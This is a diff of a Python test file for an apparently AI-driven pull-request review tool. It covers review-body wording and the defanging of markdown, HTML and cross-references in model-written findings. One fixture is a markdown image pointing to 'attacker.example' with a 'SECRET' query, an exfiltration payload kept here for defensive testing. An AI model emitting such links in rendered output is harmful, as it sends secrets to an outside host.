@@ -22,6 +22,9 @@ def fnd(file="src/a.ts", line=3, sev="major", title="T", body="B"):
     return Finding(file=file, line=line, severity=sev, title=title, body=body)
 
 
+OFF_INTRO = ("Not on a changed line, so these have no inline thread. "
+             "For each, either fix it or say why not, in one PR comment:")
+
 REVIEWABLE = {"src/a.ts": fd("src/a.ts", [1, 2, 3, 4])}
 
 
@@ -96,13 +99,39 @@ class RenderTests(unittest.TestCase):
         self.assertIn("deepseek-review", body)
         self.assertIn("`src/a.ts:9` — [major] offt: offb", body)
 
-    def test_review_body_tells_where_to_reply_to_listed_findings(self):
+    def test_review_body_inline_and_off_diff_split_the_count(self):
         off = fnd(file="src/a.ts", line=9, sev="major", title="offt", body="offb")
         body = review_body(Placed(inline=[fnd()], off_diff=[off], minor=[]), "abc1234")
-        self.assertIn("reply to the ones listed here in a PR comment", body)
+        self.assertIn("2 must-fix findings: 1 inline below, 1 listed at the end of this review.", body)
         self.assertIn("either fix it and reply inline", body)  # the §5 sentence stays intact
+        self.assertIn("Minor notes are in the `deepseek-review` check; they need no action or reply.", body)
+        self.assertEqual(body.count(OFF_INTRO), 1)
+        self.assertNotIn("These could not be attached", body)
+        self.assertNotIn("reply to the ones listed here", body)
+        self.assertNotIn("must-fix findings, inline below", body)
         plain = review_body(Placed(inline=[fnd()], off_diff=[], minor=[]), "abc1234")
         self.assertNotIn("PR comment", plain)
+        self.assertNotIn("listed at the end", plain)
+
+    def test_review_body_only_off_diff_has_no_inline_instruction(self):
+        off = fnd(file="src/a.ts", line=9, sev="major", title="offt", body="offb")
+        body = review_body(Placed(inline=[], off_diff=[off], minor=[]), "abc1234")
+        self.assertIn("review of `abc1234`: 1 must-fix finding, listed at the end of this review.", body)
+        self.assertNotIn("inline below", body)
+        self.assertNotIn("reply inline", body)
+        self.assertNotIn("either fix it and reply", body)
+        self.assertIn("Minor notes are in the `deepseek-review` check; they need no action or reply.", body)
+        self.assertEqual(body.count(OFF_INTRO), 1)
+        self.assertIn("`src/a.ts:9` — [major] offt: offb", body)
+        two = review_body(Placed(inline=[], off_diff=[off, off], minor=[]), "abc1234")
+        self.assertIn("2 must-fix findings, listed at the end of this review.", two)
+
+    def test_review_body_both_shapes_keep_singular_and_plural_right(self):
+        off = fnd(line=9, title="offt")
+        one_each = review_body(Placed(inline=[fnd()], off_diff=[off], minor=[]), "abc1234")
+        self.assertIn("2 must-fix findings: 1 inline below, 1 listed at the end of this review.", one_each)
+        many = review_body(Placed(inline=[fnd(), fnd()], off_diff=[off, off, off], minor=[]), "abc1234")
+        self.assertIn("5 must-fix findings: 2 inline below, 3 listed at the end of this review.", many)
 
     def test_review_body_singular(self):
         body = review_body(Placed(inline=[fnd()], off_diff=[], minor=[]), "abc1234")
@@ -125,6 +154,48 @@ class RenderTests(unittest.TestCase):
         self.assertNotIn(" ", body)
         # the real path is untouched in the API payload
         self.assertEqual(inline_comment(off)["path"], evil)
+
+    def assertDefanged(self, text, bad):
+        """`bad` (live markdown/HTML/reference syntax) must not survive in `text`."""
+        for b in bad:
+            self.assertNotIn(b, text)
+        self.assertIn("\u200b", text)
+
+    def test_images_links_and_html_in_model_text_do_not_render(self):
+        evil = ("![x](https://attacker.example/?d=SECRET) [a](https://x.example) "
+                "![y][r] <img src=x> <!-- hidden --> </b> <https://x.example>\n\n"
+                "[r]: https://attacker.example/p.png")
+        c = inline_comment(fnd(title=evil, body=evil))
+        self.assertDefanged(c["body"], ["](", "][", "]:", "<img", "<!--", "</b", "<https"])
+        # the visible text is unchanged apart from invisible characters
+        self.assertEqual(c["body"].replace("\u200b", ""),
+                         "**[major] %s**\n\n%s" % (" ".join(evil.split()), evil))
+
+    def test_cross_references_in_model_text_do_not_link(self):
+        c = inline_comment(fnd(title="see owner/repo#12", body="and #5, shaiu/ausie#99 too"))
+        self.assertDefanged(c["body"], ["repo#12", " #5", "ausie#99"])
+        self.assertIn("#\u200b12", c["body"])
+
+    def test_defang_reaches_review_body_and_check_summary(self):
+        f = fnd(title="![x](https://a.example/i.png) owner/repo#12", body="<img src=x> [r]: u")
+        _, summary = check_summary(
+            "review", placed=Placed(inline=[f], off_diff=[f], minor=[f]), model="m", cost=0.1)
+        body = review_body(Placed(inline=[], off_diff=[f], minor=[]), "abc1234")
+        for text in (summary, body):
+            self.assertDefanged(text, ["](", "<img", "repo#12", "]:"])
+        # our own marker is left alone
+        self.assertIn("<!-- deepseek-review:kind=review -->", summary)
+        t, s = check_summary("failed", detail="![x](https://a.example/i.png)")
+        self.assertNotIn("](", s)
+        self.assertIn("<!-- deepseek-review:kind=failed -->", s)
+
+    def test_defang_is_idempotent_and_leaves_plain_code_readable(self):
+        c = inline_comment(fnd(body="call a[i](x) and @octocat and 1 < 2 and a<b"))
+        again = inline_comment(fnd(body=c["body"].split("\n\n", 1)[1]))
+        self.assertEqual(c["body"].split("\n\n", 1)[1], again["body"].split("\n\n", 1)[1])
+        self.assertIn("1 < 2", c["body"])  # `<` followed by a space is not HTML
+        self.assertEqual(c["body"].replace("\u200b", "").split("\n\n", 1)[1],
+                         "call a[i](x) and @octocat and 1 < 2 and a<b")
 
     def test_check_summary_kinds(self):
         minor = [fnd(file="src/a.ts", line=2, sev="minor", title="nit one")]
